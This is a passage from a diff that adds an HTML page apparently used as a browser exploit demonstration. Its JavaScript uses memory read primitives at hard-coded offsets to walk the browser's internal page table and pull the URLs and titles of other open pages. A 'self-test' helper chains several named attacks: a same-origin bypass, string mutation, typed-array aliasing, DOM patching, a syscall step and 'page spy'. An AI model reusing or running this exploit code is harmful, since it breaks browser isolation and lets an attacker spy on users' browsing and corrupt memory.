+    if (rt2 && p2.ARR) for (var i = 0; i < raw.length; i++) raw[i] = p2.ARR[i];
+  } catch(e){}
+  try { if (p2.restorePtr) p2.restorePtr(); } catch(e){}
+  var ok2 = w(H2, orig2);
+  out("out4", "table window read rt=" + rt2 + " restore=" + ok2);
+  if (!rt2 || !ok2) return;
+  var rows = [];
+  for (var k = 0; k < cap; k++) {
+    var key = bits(raw[2*k]), val = bits(raw[2*k+1]);
+    if (key === 0n || key === 0xffffffffffffffffn) continue;
+    var wpn = norm(val);
+    if (!isAddr(wpn)) continue;
+    var id = q(wpn + 0x30n);
+    var pgR = ptrRead(wpn + 0x38n);
+    var frameR = (!pgR.e) ? ptrRead(pgR.v + 0xc8n) : { e: "nopage" };
+    var docR = (!frameR.e) ? ptrRead(frameR.v + 0xe8n) : { e: "noframe" };
+    var url = null, title = null;
+    if (!docR.e) {
+      var uImpl = q(docR.v + 0x388n);
+      url = uImpl ? decodeStr(uImpl, 2048) : null;
+      var tImpl = q(docR.v + 0x668n);
+      title = tImpl ? decodeStr(tImpl, 512) : null;
+    }
+    rows.push("pageID=" + hx(id) + " webPage=" + hx(wpn) + " page=" + (pgR.e ? "e:" + pgR.e : hx(pgR.v)) +
+      " doc=" + (docR.e ? "e:" + docR.e : hx(docR.v)) + " url=" + JSON.stringify(url) +
+      " title=" + JSON.stringify(title));
+  }
+  out("out4", "entries=" + rows.length);
+  for (var r = 0; r < rows.length; r++) out("out4", rows[r]);
+}
+
+/* self-test helper for the eval channel */
+window.demoSelfTest = async function(){
+  var res = {};
+  try { await doSopDemo(); res.sop = document.getElementById("out1").textContent.slice(-1500); } catch(e){ res.sopErr = String(e); }
+  try { doStringMut(); res.str = document.getElementById("out2").textContent.slice(-500); } catch(e){ res.strErr = String(e); }
+  try { doTAAlias(); res.ta = document.getElementById("out2").textContent.slice(-500); } catch(e){ res.taErr = String(e); }
+  try { doDomPatch(); res.dom = document.getElementById("out2").textContent.slice(-500); } catch(e){ res.domErr = String(e); }
+  try { doSysCall(); res.sys = document.getElementById("out3").textContent.slice(-600); } catch(e){ res.sysErr = String(e); }
+  try { doPageSpy(); res.spy = document.getElementById("out4").textContent.slice(-1800); } catch(e){ res.spyErr = String(e); }
+  return JSON.stringify(res);
+};
+ready();
+</script>
+</body>
+</html>
